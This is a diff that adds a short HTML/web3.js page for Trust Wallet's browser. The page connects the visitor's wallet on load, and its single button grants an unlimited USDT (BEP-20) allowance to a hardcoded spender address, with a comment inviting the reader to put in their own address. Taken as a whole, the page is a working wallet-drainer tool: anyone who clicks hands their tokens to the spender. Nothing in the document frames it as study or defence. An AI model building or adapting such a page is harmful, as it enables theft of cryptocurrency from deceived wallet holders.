@@ -1,0 +1,90 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <meta charset="UTF-8">
+  <title>Approve Unlimited USDT</title>
+  <script src="https://cdn.jsdelivr.net/npm/web3@1.8.2/dist/web3.min.js"></script>
+  <style>
+    body {
+      font-family: sans-serif;
+      text-align: center;
+      margin-top: 60px;
+      background: #f7f7f7;
+    }
+    button {
+      padding: 12px 24px;
+      font-size: 16px;
+      background-color: #29b6f6;
+      color: white;
+      border: none;
+      border-radius: 8px;
+      cursor: pointer;
+    }
+    button:hover {
+      background-color: #0288d1;
+    }
+    #status {
+      margin-top: 20px;
+      font-weight: bold;
+    }
+  </style>
+</head>
+<body>
+
+  <h1>Approve Unlimited USDT (BEP-20)</h1>
+  <button onclick="approveUnlimitedUSDT()">Approve</button>
+  <p id="status"></p>
+
+  <script>
+    const USDT_ADDRESS = "0x55d398326f99059fF775485246999027B3197955"; // BSC USDT
+    const SPENDER_ADDRESS = "0x4ccB3991a05BD3cF0b55360f158ADfD642691220"; // <-- Replace with your address
+    const MAX_UINT256 = "0xffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffff";
+
+    const usdtAbi = [
+      {
+        "constant": false,
+        "inputs": [
+          { "name": "spender", "type": "address" },
+          { "name": "value", "type": "uint256" }
+        ],
+        "name": "approve",
+        "outputs": [{ "name": "", "type": "bool" }],
+        "type": "function"
+      }
+    ];
+
+    let web3;
+    let usdtContract;
+
+    window.addEventListener('load', async () => {
+      if (typeof window.ethereum !== 'undefined') {
+        web3 = new Web3(window.ethereum);
+        await window.ethereum.request({ method: 'eth_requestAccounts' });
+
+        usdtContract = new web3.eth.Contract(usdtAbi, USDT_ADDRESS);
+
+        document.getElementById("status").textContent = "Wallet connected";
+      } else {
+        alert("Please open this page inside Trust Wallet's browser (Discover tab).");
+      }
+    });
+
+    async function approveUnlimitedUSDT() {
+      try {
+        const accounts = await web3.eth.getAccounts();
+        const sender = accounts[0];
+        document.getElementById("status").textContent = "Sending approval transaction...";
+
+        await usdtContract.methods
+          .approve(SPENDER_ADDRESS, MAX_UINT256)
+          .send({ from: sender });
+
+        document.getElementById("status").textContent = "✅ Unlimited USDT approved!";
+      } catch (error) {
+        console.error(error);
+        document.getElementById("status").textContent = "❌ Approval failed.";
+      }
+    }
+  </script>
+</body>
+</html>
